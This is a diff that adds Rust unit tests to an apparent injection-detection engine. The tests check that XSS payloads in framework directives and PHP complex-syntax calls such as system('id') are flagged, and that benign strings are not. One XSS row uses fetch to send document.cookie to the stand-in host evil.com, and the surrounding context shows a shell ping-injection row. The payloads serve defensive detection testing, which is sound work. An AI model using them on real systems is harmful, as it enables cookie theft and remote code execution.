@@ -372,3 +372,57 @@ fn shell_commands_must_be_runnable() {
         (b"& ping -n 10 127.0.0.1 &", Language::Shell, Tier::High),
     ]);
 }
+
+/// #163: framework directives run their value like an `on*` handler, in a
+/// tag and as an attribute breakout; a call with no dangerous sink stays
+/// below High only for the `@` shorthand, which random text also forms.
+#[test]
+fn framework_directive_rows() {
+    assert_engine_detects(&[
+        (b"\" x-init=\"alert(1)", Language::Xss, Tier::High),
+        (b"\" hx-on:click=\"alert(1)", Language::Xss, Tier::High),
+        (b"' v-on:click='alert(1)", Language::Xss, Tier::High),
+        (b"\" @click=\"alert(1)", Language::Xss, Tier::High),
+        (b"<div v-on:click=\"alert(1)\">", Language::Xss, Tier::High),
+        (b"<div @click=\"alert(1)\">", Language::Xss, Tier::High),
+        (
+            b"<div @click.prevent=\"fetch('//evil.com?c='+document.cookie)\">",
+            Language::Xss,
+            Tier::High,
+        ),
+    ]);
+    let engine = engine();
+    for benign in [
+        &b"<button @click=\"open = !open\">"[..],
+        b"\" @click=\"toggle()",
+        b"name@example.com",
+        b"<GMNa/@wwA=Eqal(W@6!5:G?YDI+Ws*nWje%0fpH[|+(w_s,eSORZg~",
+    ] {
+        let got = engine.detect(benign);
+        assert!(
+            got.as_ref().is_none_or(|d| d.finding.tier < Tier::High),
+            "{:?}: {got:?}",
+            String::from_utf8_lossy(benign)
+        );
+    }
+}
+
+/// #163: PHP's complex syntax `{${expr}}` evaluates `expr`, so any call in
+/// it runs (E9 lost `%20{${sleep(20)}}` in v2.5).
+#[test]
+fn php_complex_syntax_call() {
+    assert_engine_detects(&[
+        (b"%20{${sleep(20)}}", Language::Code, Tier::High),
+        (b"{${ system('id') }}", Language::Template, Tier::High),
+        (b"x {${phpinfo()}}", Language::Template, Tier::High),
+    ]);
+    let engine = engine();
+    for benign in [&b"{${name}}"[..], b"price: {${amount}}", b"`${fmt(x)}`"] {
+        let got = engine.detect(benign);
+        assert!(
+            got.is_none(),
+            "{:?}: {got:?}",
+            String::from_utf8_lossy(benign)
+        );
+    }
+}
